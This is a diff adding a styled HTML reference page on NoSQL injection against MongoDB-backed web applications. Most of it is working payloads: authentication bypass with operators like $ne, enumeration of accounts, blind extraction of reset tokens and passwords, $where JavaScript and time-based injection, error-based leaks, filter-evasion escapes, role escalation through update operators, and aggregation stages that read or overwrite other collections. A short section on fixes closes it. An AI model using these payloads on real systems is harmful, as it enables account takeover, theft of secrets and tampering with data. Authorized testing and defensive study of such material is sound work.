@@ -1,0 +1,265 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>NoSQL injection — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">NoSQL <span>injection</span></div>
+  <span class="tag">NoSQL injection reference · MongoDB operators, JavaScript and pipelines</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>NoSQL injection — Reference</h1>
+    <div class="sub">The query is a document. Whoever chooses its shape chooses what it asks</div>
+  </div>
+  <div id="content">
+<p>A practical reference for <strong>injection into MongoDB queries</strong> from a web application. Every payload here was checked on MongoDB 8.0 behind PHP 8.3; where other stacks behave differently, it says so. Use only on systems you are authorized to test.</p>
+<h1 id="workflow">Workflow</h1>
+<pre><code><span class="ln">1. Is it MongoDB? (24-character hexadecimal ids, {"$oid": ...}, errors that say Mongo, BSON or "Cast to")</span><span class="ln">2. Find what reaches a query: sign-ins, searches, filters in the address, tokens, codes, sorting, profile updates.</span><span class="ln">3. Send a condition where a text is expected: {"$ne": null} in JSON, field[$ne]=x in a form or in the address.</span><span class="ln">4. Send a quote. A JavaScript error means $where; a JSON error means the query is written as text.</span><span class="ln">5. No difference to see? Count results, compare status codes, then measure time.</span><span class="ln">6. Once a question can be answered with yes or no, script it: length first, then one character at a time.</span></code></pre>
+<h1 id="operators">Conditions instead of values</h1>
+<p>A filter such as <code>{"category": "garden"}</code> asks for an exact value. If the application lets the visitor supply an <strong>object</strong> where it expects a text, the visitor writes the condition.</p>
+<table>
+<thead><tr><th>Sent</th><th>The filter becomes</th><th>Matches</th></tr></thead>
+<tbody>
+<tr><td><code>{"$ne": "x"}</code></td><td><code>{"category": {"$ne": "x"}}</code></td><td>everything not called x, and documents without the field</td></tr>
+<tr><td><code>{"$gt": ""}</code></td><td><code>{"category": {"$gt": ""}}</code></td><td>every text that is not empty</td></tr>
+<tr><td><code>{"$regex": "^back"}</code></td><td><code>{"category": {"$regex": "^back"}}</code></td><td>texts that start with back</td></tr>
+<tr><td><code>{"$in": ["a", "b"]}</code></td><td><code>{"category": {"$in": ["a", "b"]}}</code></td><td>either of the two</td></tr>
+<tr><td><code>{"$nin": ["a"]}</code></td><td><code>{"category": {"$nin": ["a"]}}</code></td><td>anything but a</td></tr>
+<tr><td><code>{"$exists": true}</code></td><td><code>{"category": {"$exists": true}}</code></td><td>documents that have the field</td></tr>
+</tbody>
+</table>
+<p>How an object gets through depends on what reads the request:</p>
+<pre><code><span class="ln"><span class="c-cmt"># JSON body: objects travel as they are</span></span><span class="ln">{"category": {"$ne": "x"}}</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># a form or the address, where the framework builds structures from brackets</span></span><span class="ln">category[$ne]=x</span><span class="ln">category[$in][]=a&amp;category[$in][]=b</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># from a shell: -g stops curl from reading the brackets itself</span></span><span class="ln">curl -s -g 'http://target/catalogue?category[$ne]=x'</span><span class="ln">curl -s http://target/login -d 'username=admin' -d 'password[$ne]=x'</span></code></pre>
+<table>
+<thead><tr><th>Stack</th><th>Brackets in a form</th><th>Brackets in the address</th><th>JSON</th></tr></thead>
+<tbody>
+<tr><td>PHP, Rails, Sinatra</td><td>yes</td><td>yes</td><td>yes</td></tr>
+<tr><td>Express 4</td><td>yes, with <code>extended: true</code></td><td>yes</td><td>yes</td></tr>
+<tr><td>Express 5</td><td>only with <code>extended: true</code></td><td>no</td><td>yes</td></tr>
+<tr><td>Flask, FastAPI, Django, Fastify</td><td>no</td><td>no</td><td>yes</td></tr>
+</tbody>
+</table>
+<blockquote>
+<p>If brackets do nothing, send JSON even when the page has an ordinary form: many endpoints read both. And the other way round.</p>
+</blockquote>
+<h1 id="sign-in">Signing in without the password</h1>
+<pre><code><span class="ln"><span class="c-cmt"># the classic: the user is known</span></span><span class="ln">{"username": "admin", "password": {"$ne": null}}</span><span class="ln">username=admin&amp;password[$ne]=x</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># every one of these does the same job when $ne is refused</span></span><span class="ln">{"$gt": ""}    {"$gte": ""}    {"$lt": "~"}    {"$regex": ""}    {"$exists": true}</span><span class="ln">{"$nin": []}   {"$not": {"$eq": "x"}}    {"$type": "string"}</span></code></pre>
+<p>It only works when the <strong>database</strong> compares the password. If the application fetches the account and compares a hash itself, the operator on the password does nothing (often a 500), but an operator on the <strong>username</strong> still chooses the account, and other fields of the request may reach other queries.</p>
+<h1 id="which-account">Which account</h1>
+<p><code>findOne</code> returns the first match, usually the oldest account. To reach another one:</p>
+<pre><code><span class="ln"><span class="c-cmt"># by name</span></span><span class="ln">{"username": {"$regex": "^adm"}, "password": {"$ne": null}}</span><span class="ln">{"username": {"$in": ["admin", "administrator", "root"]}, "password": {"$ne": null}}</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># walk them all: leave out the ones already seen</span></span><span class="ln">{"username": {"$nin": ["guest"]}, "password": {"$ne": null}}</span><span class="ln">{"username": {"$nin": ["guest", "ana"]}, "password": {"$ne": null}}</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># or the next one in alphabetical order</span></span><span class="ln">{"username": {"$gt": "ana"}, "password": {"$ne": null}}</span></code></pre>
+<p>A list of passwords fits in one request, which sidesteps a limit on attempts: <code>{"username": "admin", "password": {"$in": ["123456", "admin", "letmein"]}}</code>.</p>
+<h1 id="blind">Reading a value with yes and no</h1>
+<p>Any page that answers differently for "found" and "not found" reads a field one character at a time. Tokens, codes and API keys are the usual targets: they are compared in the database even where passwords are not.</p>
+<pre><code><span class="ln"><span class="c-cmt"># is there a valid token that starts with a?</span></span><span class="ln">GET /reset?token[$regex]=^a</span><span class="ln">{"token": {"$regex": "^a"}}</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># length, then a range, then the character</span></span><span class="ln">{"$regex": "^.{20}$"}      {"$regex": "^[0-7]"}      {"$regex": "^3"}</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># without $regex: compare alphabetically</span></span><span class="ln">{"$gte": "m"}</span></code></pre>
+<blockquote>
+<p>Read the token on a request that only <strong>looks</strong> at it. A request that uses it (<code>POST /reset</code> with <code>{"$ne": null}</code>) changes a real password, for whoever has a token pending.</p>
+</blockquote>
+<p>Escape what you read before putting it back into a pattern (<code>.</code>, <code>+</code>, <code>$</code>, <code>{</code>). A request <strong>without</strong> the field is worth trying too: code that then looks for <code>{"token": null}</code> finds every document that has no token.</p>
+<h1 id="javascript">JavaScript: $where</h1>
+<p><code>$where</code> runs a line of JavaScript on each document, with the document as <code>this</code>. When the application pastes input into that line, the input is code.</p>
+<pre><code><span class="ln"><span class="c-cmt"># the application runs:  this.tool == 'INPUT'</span></span><span class="ln">x' || '1'=='1</span><span class="ln">x'; return true; var z='</span><span class="ln">x' || this.role=='admin' || '1'=='2</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># a null byte cuts off whatever follows; // and /* do not work here</span></span><span class="ln">x' || 1==1%00</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># questions about the document</span></span><span class="ln">admin' &amp;&amp; this.password.length==8 &amp;&amp; '1'=='1</span><span class="ln">admin' &amp;&amp; this.password[0]=='a' &amp;&amp; '1'=='1</span><span class="ln">admin' &amp;&amp; Object.keys(this).length==5 &amp;&amp; '1'=='1</span></code></pre>
+<p>A lone quote that produces an error where <code>\'</code> does not is the sign. Inside <code>$where</code> there is no <code>db</code>, no files and no network: it reads the current document and nothing else.</p>
+<h1 id="time">Nothing to see: time</h1>
+<p><code>sleep(ms)</code> exists inside <code>$where</code>. Put the question in front of it.</p>
+<pre><code><span class="ln">&lt;known user&gt;' &amp;&amp; sleep(2000) &amp;&amp; '1'=='1</span><span class="ln">&lt;known user&gt;' &amp;&amp; this.password[0]=='a' &amp;&amp; sleep(2000) &amp;&amp; '1'=='1</span><span class="ln">&lt;known user&gt;' &amp;&amp; this.password.charCodeAt(0) &gt; 109 &amp;&amp; sleep(500) &amp;&amp; '1'=='1</span></code></pre>
+<p>Fix the document first (<code>this.number == 'M-0001' &amp;&amp; ...</code>): the sleep runs once for every document the condition reaches, and a collection of a thousand accounts hangs the page. With <code>charCodeAt(n) &gt; m</code> a character costs seven requests. Verify the whole value with one last request (<code>this.field == '...'</code>): one slow answer on a busy server flips a bit.</p>
+<h1 id="whole-body">The body is the filter</h1>
+<p>Some code passes the whole request to the database: <code>find(body)</code>. Then the visitor can add keys, and <code>$where</code> at the top level turns a sign-in into an oracle about the account.</p>
+<pre><code><span class="ln">{"username": "admin", "password": {"$ne": null}, "$where": "false"}     -&gt; refused</span><span class="ln">{"username": "admin", "password": {"$ne": null}, "$where": "true"}      -&gt; accepted</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># the names of the fields, then any value</span></span><span class="ln">"$where": "Object.keys(this).join(',').charCodeAt(0) &gt; 96"</span><span class="ln">"$where": "this.resetToken.charCodeAt(0) &gt; 96"</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># without JavaScript: choose the account by a field, or ask whether a field exists</span></span><span class="ln">{"$or": [{"role": "admin"}, {"isAdmin": true}], "password": {"$ne": null}}</span><span class="ln">{"username": "admin", "password": {"$ne": null}, "resetToken": {"$exists": true}}</span></code></pre>
+<p><code>$where</code> only works at the top level of a filter, never inside a field. If the application picks the fields one by one, added keys are ignored.</p>
+<h1 id="errors">Errors that quote data</h1>
+<p>When the page shows the database's error, one request is enough.</p>
+<pre><code><span class="ln"><span class="c-cmt"># JavaScript: fail on purpose, with the document in the message</span></span><span class="ln">{"$where": "throw new Error(JSON.stringify(this))"}</span><span class="ln">x'; throw new Error(JSON.stringify(this)); var z='</span><span class="ln">{"$where": "if (this.role == 'admin') throw new Error(JSON.stringify(this))"}</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># no JavaScript: a conversion that fails quotes the value</span></span><span class="ln">{"$expr": {"$toInt": "$secret"}}</span><span class="ln">-&gt; Failed to parse number 'the value' in $convert with no onError value</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># the names of the fields, the same way</span></span><span class="ln">{"$expr": {"$toInt": {"$reduce": {"input": {"$objectToArray": "$$ROOT"}, "initialValue": "",</span><span class="ln">                                  "in": {"$concat": ["$$value", "$$this.k", ","]}}}}}</span></code></pre>
+<h1 id="json-text">The query is written as text</h1>
+<p>Some code builds the filter as a string: <code>'{"user":"' + u + '","pin":"' + p + '"}'</code>. Objects are not needed, a double quote is.</p>
+<pre><code><span class="ln"><span class="c-cmt"># a lone " breaks it: that is the test</span></span><span class="ln">pin=","pin":{"$ne":""},"$comment":"</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># the text becomes</span></span><span class="ln">{"user":"admin","pin":"","pin":{"$ne":""},"$comment":""}</span></code></pre>
+<p>A key that appears twice keeps its <strong>last</strong> value, and <code>$comment</code> accepts any text, so it swallows the quote that is left over. The injection has to go in the last field that the application writes, or it has to repeat every key that comes after it.</p>
+<h1 id="filters">When it is filtered</h1>
+<table>
+<thead><tr><th>Blocked</th><th>Try</th></tr></thead>
+<tbody>
+<tr><td><code>$ne</code></td><td><code>{"$gt": ""}</code>, <code>{"$regex": ""}</code>, <code>{"$nin": []}</code></td></tr>
+<tr><td>A list of operator names</td><td><code>{"$not": {"$eq": "x"}}</code>, <code>{"$type": "string"}</code>, <code>{"$lt": "~"}</code></td></tr>
+<tr><td>The <code>$</code> character in the request</td><td><code>{"\u0024ne": null}</code> in JSON, <code>password[%24ne]=x</code> in a form</td></tr>
+<tr><td>Objects in the password</td><td>an object in the username, or a request without the password field</td></tr>
+<tr><td>Keys that start with <code>$</code>, after decoding</td><td>no operators; missing fields and <code>null</code> still work</td></tr>
+</tbody>
+</table>
+<p>A check on the <strong>text</strong> of a request and a parser that reads the same request afterwards do not see the same thing. Escapes (<code>\u0024</code>, <code>%24</code>) are resolved by the parser.</p>
+<h1 id="updates">Updates</h1>
+<p>If an update document, or part of one, comes from the request, there are more operators than the one the code checks.</p>
+<pre><code><span class="ln">{"$set": {"role": "admin"}}             the obvious one, and the one that gets blocked</span><span class="ln">{"$rename": {"phone": "role"}}          move a value I may write into a field I may not</span><span class="ln">{"$min": {"role": "admin"}}             sets the field when the new value sorts lower ($max: higher)</span><span class="ln">{"$push": {"roles": "admin"}}           when permissions are a list</span><span class="ln">{"$inc": {"balance": 1000}}             add</span><span class="ln">{"$unset": {"locked": ""}}              remove</span><span class="ln">[{"$set": {"email": "$password"}}]      a pipeline as the update: copy a hidden field into a visible one</span></code></pre>
+<p>A document without operators (<code>{"role": "admin"}</code>) is a <strong>replacement</strong> in some drivers and an error in others. If the filter of the update is also yours, the change lands on somebody else's document.</p>
+<h1 id="pipelines">Pipelines</h1>
+<p><code>find</code> stays in its collection. An aggregation pipeline does not have to.</p>
+<pre><code><span class="ln"><span class="c-cmt"># append another collection to the results</span></span><span class="ln">[{"$unionWith": "users"}]</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># join another collection to one document (nothing has the field zq, so everything matches)</span></span><span class="ln">[{"$limit": 1}, {"$lookup": {"from": "users", "localField": "zq", "foreignField": "zq", "as": "u"}}]</span><span class="ln">[{"$limit": 1}, {"$lookup": {"from": "users", "pipeline": [], "as": "u"}}]</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># a collection that does not exist gives no error: guess names and count the results</span></span><span class="ln">users  accounts  members  admins  sessions  tokens  secrets  config  settings</span><span class="ln blank">&nbsp;</span><span class="ln"><span class="c-cmt"># writing, where it is allowed (never $out onto a collection that exists: it replaces it)</span></span><span class="ln">[{"$limit": 1}, {"$replaceWith": {"username": "zq", "role": "admin"}}, {"$merge": {"into": "users"}}]</span></code></pre>
+<p>Both stages stay inside the database they run in. Inside <code>$match</code>, <code>$where</code> is not allowed (<code>$where is not allowed in this context</code>), but <code>$or</code>, <code>$regex</code> and <code>$expr</code> are.</p>
+<h1 id="reporting-and-fixing">Reporting and fixing</h1>
+<p>Report what was read or changed, with the request that did it, not only that an operator was accepted.</p>
+<ul>
+<li><strong>Types first.</strong> A password, a token and an id are texts: reject anything that is not (<code>is_string</code>, a schema, <code>express-mongo-sanitize</code>). This one check stops most of the above.</li>
+<li>Build the filter from named fields. Never pass the request, or a string glued together, to <code>find</code>, <code>update</code> or <code>aggregate</code>.</li>
+<li>Do not use <code>$where</code> with input. If JavaScript is not needed at all, start the server with <code>--noscripting</code>.</li>
+<li>Compare secrets in the application, in constant time, and store passwords hashed.</li>
+<li>Updates: write an allow-list of fields and build <code>$set</code> yourself.</li>
+<li>Reports: the user chooses parameters, the code writes the stages. The database account behind a report should only be able to read what the report needs.</li>
+<li>Keep database errors in the log.</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='websec-reference-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
